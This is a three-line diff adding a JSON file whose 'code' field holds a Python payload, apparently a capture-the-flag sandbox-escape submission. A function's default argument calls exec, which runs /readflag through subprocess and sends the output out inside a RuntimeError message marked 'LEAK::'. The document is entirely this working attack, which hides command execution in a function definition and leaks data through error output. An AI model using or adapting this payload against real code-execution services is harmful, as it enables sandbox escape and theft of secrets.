@@ -1,0 +1,3 @@
+{
+  "code": "def _leak(_=exec(\"import subprocess as _s, builtins as _b\\n_b._LF_EXFIL = _s.check_output(['/readflag']).decode().strip()\\nraise RuntimeError('LEAK::' + _b._LF_EXFIL)\")):\n    pass"
+}
